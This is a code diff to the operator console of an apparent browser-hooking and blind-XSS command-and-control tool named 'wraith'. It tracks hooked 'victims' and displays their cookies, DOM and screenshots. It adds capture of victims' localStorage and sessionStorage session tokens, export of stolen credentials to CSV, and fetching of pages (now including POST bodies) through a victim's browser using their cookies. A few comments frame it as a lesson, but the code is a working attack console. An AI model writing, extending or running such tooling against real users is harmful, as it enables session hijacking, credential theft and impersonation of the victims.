@@ -2,9 +2,11 @@
 (function () {
   'use strict';
 
-  // optional ?key=... is forwarded to the server gate
+  // optional ?key=... on the console URL rides the WebSocket as
+  // Sec-WebSocket-Protocol ("wraith-key, <key>") — so the password never
+  // lands in the request line / server access log (the ?key= WS channel did).
   var key = new URLSearchParams(location.search).get('key');
-  var WS = location.origin.replace(/^http/, 'ws') + '/ws/operator' + (key ? '?key=' + encodeURIComponent(key) : '');
+  var WS = location.origin.replace(/^http/, 'ws') + '/ws/operator';
 
   var $ = function (id) { return document.getElementById(id); };
   var conn = $('conn'), connText = $('connText');
@@ -29,7 +31,7 @@
   // ---- WebSocket --------------------------------------------------------
   var ws, backoff = 1000;
   function connect() {
-    ws = new WebSocket(WS);
+    ws = key ? new WebSocket(WS, ['wraith-key', encodeURIComponent(key)]) : new WebSocket(WS);
     ws.onopen = function () { conn.classList.add('up'); connText.textContent = 'connected'; backoff = 1000; };
     ws.onclose = function () {
       conn.classList.remove('up'); connText.textContent = 'reconnecting…';
@@ -110,12 +112,12 @@
     });
     victimList.innerHTML = sorted.map(function (v) {
       var sel = state.selected === v.id ? ' sel' : '';
-      // status sub-tags: live/lost hook + whether blind-XSS loot has landed.
+      // status sub-tags: live/lost/beacon + whether blind-XSS loot has landed.
       var cap = state.capture[v.id];
       var bxss = cap && (cap.meta || cap.dom || cap.screenshot);
       var tags = v.online
         ? '<span class="vtag live">live hooked</span>'
-        : '<span class="vtag lost">hook lost</span>';
+        : (v.beaconOnly ? '<span class="vtag">beacon only</span>' : '<span class="vtag lost">hook lost</span>');
       if (bxss) tags += '<span class="vtag bxss">✓ bxss fired</span>';
       if (v.activeModule) tags += '<span class="vtag overlay">overlay: ' + esc(v.activeModule) + '</span>';
       var trash =
@@ -124,15 +126,23 @@
         '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" ' +
         'stroke-linecap="round" stroke-linejoin="round">' +
         '<path d="M3 6h18"/><path d="M8 6V4h8v2"/><path d="M6 6l1 14h10l1-14"/><path d="M10 11v6M14 11v6"/></svg></button>';
-      return '<div class="vcard' + sel + '" data-id="' + v.id + '">' +
+      return '<div class="vcard' + sel + '" data-id="' + v.id + '" ' +
+        'title="id ' + esc(v.id) + (v.label ? '' : ' — double-click to label') + '">' +
         '<div class="row1"><span class="vstat' + (v.online ? '' : ' off') + '"></span>' +
-        '<span class="id">' + esc(v.id) + '</span>' +
-        '<span class="when">' + (v.online ? 'online' : ago(v.lastSeen)) + '</span>' + trash + '</div>' +
+        '<span class="id">' + esc(v.label || v.id) + '</span>' +
         '<div class="meta">' + esc(v.fp.browser || '?') + ' · ' + esc(v.fp.os || '?') + ' · ' + esc(v.fp.ip || '?') + '</div>' +
         '<div class="vtags">' + tags + '</div></div>';
     }).join('');
     [].forEach.call(victimList.querySelectorAll('.vcard'), function (c) {
       c.onclick = function () { state.selected = c.getAttribute('data-id'); renderVictims(); renderDetail(); };
+      c.ondblclick = function (e) {
+        e.stopPropagation();
+        var id = c.getAttribute('data-id');
+        var vv = vget(id);
+        var lab = window.prompt('Label this browser (blank clears):', vv && vv.label ? vv.label : '');
+        if (lab === null) return;
+        sendCmd({ type: 'label', victimId: id, label: lab.trim() });
+      };
     });
     [].forEach.call(victimList.querySelectorAll('.vdel'), function (b) {
       b.onclick = function (e) {
@@ -175,7 +185,7 @@
     detailEl.innerHTML =
       '<div class="row1" style="display:flex;align-items:center;gap:10px;margin-bottom:14px">' +
         '<span class="vstat' + (v.online ? '' : ' off') + '"></span>' +
-        '<span class="id" style="font-family:var(--mono);color:var(--accent);font-size:16px;font-weight:700">' + esc(v.id) + '</span>' +
+        '<span class="id" style="font-family:var(--mono);color:var(--accent);font-size:16px;font-weight:700">' + esc(v.label || v.id) + (v.label ? ' <small style="color:var(--muted);font-weight:400">' + esc(v.id) + '</small>' : '') + '</span>' +
         '<span style="color:var(--muted)">' + (v.online ? 'online' : 'offline · ' + ago(v.lastSeen)) + '</span></div>' +
       '<dl class="fp-grid">' + rows + '</dl>' +
       '<button class="btn mirror-open" id="btnMirror" type="button">' +
@@ -199,7 +209,7 @@
       b.onclick = function () {
         var tid = b.getAttribute('data-task');
         if (tid === 'capture') {
-          state.capture[v.id] = { meta: null, cookies: [], dom: null, screenshot: null, info: [], running: true, at: Date.now() };
+          state.capture[v.id] = { meta: null, cookies: [], dom: null, screenshot: null, storage: null, info: [], running: true, at: Date.now() };
           renderCapture();
         } else {
           state.recon[v.id] = state.recon[v.id] || {};
@@ -415,13 +425,14 @@
   // ---- page capture (blind-XSS loot) -----------------------------------
   function onCaptureResult(m) {
     var c = state.capture[m.victimId] = state.capture[m.victimId] ||
-      { meta: null, cookies: [], dom: null, screenshot: null, info: [], running: true, at: Date.now() };
+      { meta: null, cookies: [], dom: null, screenshot: null, storage: null, info: [], running: true, at: Date.now() };
     c.running = true;
     var r = m.result || {};
     if (r.kind === 'meta') c.meta = r;
     else if (r.kind === 'cookies') c.cookies = r.cookies || [];
     else if (r.kind === 'dom') c.dom = { length: r.length, truncated: r.truncated, html: r.html };
     else if (r.kind === 'screenshot') { c.screenshot = r.dataUrl; c.shotDims = (r.w && r.h) ? (r.w + '×' + r.h) : ''; }
+    else if (r.kind === 'storage') c.storage = r.stores || [];
     else if (r.kind === 'info') c.info.push(r.text);
     logLine('cmd', '[' + m.victimId + '] capture: ' + (r.kind === 'info' ? r.text : r.kind));
     // first loot signal flips the sidebar's "bxss fired" tag — refresh the roster.
@@ -541,6 +552,28 @@
       html += '<div class="cap-empty">none readable — all HttpOnly, or none set. That is the HttpOnly lesson.</div>';
     } else { html += '<div class="cap-empty">…</div>'; }
 
+    html += '<div class="cap-sub">Web Storage <em>localStorage / sessionStorage — where modern apps keep session tokens</em></div>';
+    if (c.storage && c.storage.length) {
+      html += c.storage.map(function (st) {
+        var body;
+        if (st.error) body = '<div class="cap-empty">' + esc(st.error) + '</div>';
+        else if (!st.items || !st.items.length) body = '<div class="cap-empty">empty — this origin keeps nothing in ' + esc(st.store) + '</div>';
+        else {
+          body = '<table class="rc-table"><thead><tr><th>key</th><th>value</th></tr></thead><tbody>' +
+            st.items.slice(0, 50).map(function (it) {
+              var v = String(it.v == null ? '' : it.v);
+              if (v.length > 300) v = v.slice(0, 300) + '…';
+              return '<tr><td>' + esc(it.k) + (it.len > 2000 ? ' <em>(+' + (it.len - 2000) + '…)</em>' : '') + '</td><td>' + esc(v) + '</td></tr>';
+            }).join('') + '</tbody></table>';
+          if (st.count > 50) body += '<div class="cap-empty">' + (st.count - 50) + ' more keys…</div>';
+        }
+        return '<div><div class="cap-sub" style="margin-top:10px">' + esc(st.store) +
+          (st.count != null ? ' <em>(' + st.count + ' keys)</em>' : '') + '</div>' + body + '</div>';
+      }).join('');
+    } else if (!c.running) {
+      html += '<div class="cap-empty">no web-storage data (captured before storage exfil landed)</div>';
+    } else { html += '<div class="cap-empty">…</div>'; }
+
     html += '<div class="cap-sub">Screenshot</div>';
     if (c.screenshot) {
       html += '<a class="cap-shot" href="' + c.screenshot + '" target="_blank" rel="noopener">' +
@@ -620,6 +653,42 @@
     }).join('');
   }
 
+  // ---- export (engagement artifacts) ------------------------------------
+  function download(name, text, type) {
+    var a = document.createElement('a');
+    a.href = URL.createObjectURL(new Blob([text], { type: type }));
+    a.download = name;
+    document.body.appendChild(a); a.click();
+    setTimeout(function () { URL.revokeObjectURL(a.href); a.remove(); }, 1000);
+  }
+  function exportJson() {
+    download('wraith-sessions.json', JSON.stringify({
+      exportedAt: new Date().toISOString(),
+      victims: state.victims,
+      capture: state.capture,
+      scan: state.scan,
+      recon: state.recon,
+      loot: state.loot
+    }, null, 1), 'application/json');
+  }
+  function exportCsv() {
+    var rows = [['victim', 'module', 'field', 'value', 'at']];
+    state.loot.forEach(function (l) {
+      Object.keys(l.data || {}).forEach(function (k) {
+        rows.push([l.victimId, l.module, k, String(l.data[k]), new Date(l.at).toISOString()]);
+      });
+    });
+    download('wraith-credentials.csv', rows.map(function (r) {
+      return r.map(function (c) {
+        c = String(c == null ? '' : c);
+        return /[",\n]/.test(c) ? '"' + c.replace(/"/g, '""') + '"' : c;
+      }).join(',');
+    }).join('\n'), 'text/csv');
+  }
+  var ej = $('btnExportJson'), ec = $('btnExportCsv');
+  if (ej) ej.onclick = exportJson;
+  if (ec) ec.onclick = exportCsv;
+
   // ---- feed -------------------------------------------------------------
   function logEvent(m) { logLine(m.level || 'cmd', '[' + (m.victimId || '-') + '] ' + m.text, m.at); }
   function logLine(cls, text, at) {
@@ -646,7 +715,7 @@
   // each click is fetched THROUGH the victim (same-origin, carries their cookies)
   // and the returned HTML is stored + shown. The captured DOM is the "home" page,
   // so a recreation exists even for an offline session.
-  var mirrorVictim = null, mmModal = null, mmFrame = null;
+  var mirrorVictim = null, mmModal = null, mmFrame = null, mirrorToken = '';
 
   function escAttr(s) { return String(s == null ? '' : s).replace(/"/g, '&quot;'); }
 
@@ -684,7 +753,7 @@
     var html = (page.html || '').replace(/<script[\s\S]*?<\/script>/gi, '');
     var base = '<base href="' + escAttr(page.finalUrl || page.url || '') + '">';
     var s = '<scr' + 'ipt>(function(){' +
-      'function nav(u){try{parent.postMessage({from:"wraith-mirror",href:u},"*")}catch(e){}}' +
+      'function nav(u){try{parent.postMessage({from:"wraith-mirror",href:u,t:' + JSON.stringify(mirrorToken) + '},"*")}catch(e){}}' +
       'document.addEventListener("click",function(e){' +
       'var a=e.target&&e.target.closest?e.target.closest("a[href]"):null;' +
       'if(!a)return;e.preventDefault();e.stopPropagation();if(a.href)nav(a.href);},true);' +
@@ -719,6 +788,10 @@
     else if (page && page.error) { ov.hidden = false; ov.textContent = 'fetch failed: ' + page.error + ' (cross-origin reads are blocked by the Same-Origin Policy)'; }
     else ov.hidden = true;
 
+    // Per-render token identifies messages from the CURRENT mirror document:
+    // e.source !== iframe.contentWindow is unreliable for (src)doc frames in
+    // Chromium, so we can't gate on window identity.
+    mirrorToken = Math.floor(Math.random() * 1e15).toString(36);
     mmFrame.srcdoc = (page && page.html && !page.error) ? mirrorDoc(page) : '';
   }
 
@@ -755,9 +828,14 @@
     };
     document.addEventListener('keydown', function (e) { if (e.key === 'Escape' && !mmModal.hidden) closeMirror(); });
     window.addEventListener('message', function (e) {
-      if (!mmFrame || e.source !== mmFrame.contentWindow) return;   // only our mirror iframe
       var d = e.data;
-      if (d && d.from === 'wraith-mirror' && d.href) mirrorReq('mirror-fetch', { url: d.href });
+      if (!d || d.from !== 'wraith-mirror' || !d.href) return;
+      if (d.t !== mirrorToken) return;              // stale mirror document
+        var mo = { url: d.href };
+        var ms = $('mmMethod'), mb = $('mmBody');
+        if (ms && ms.value !== 'GET') mo.method = ms.value;
+        if (mb && mb.value) mo.body = mb.value;
+        mirrorReq('mirror-fetch', mo);
     });
   })();
 
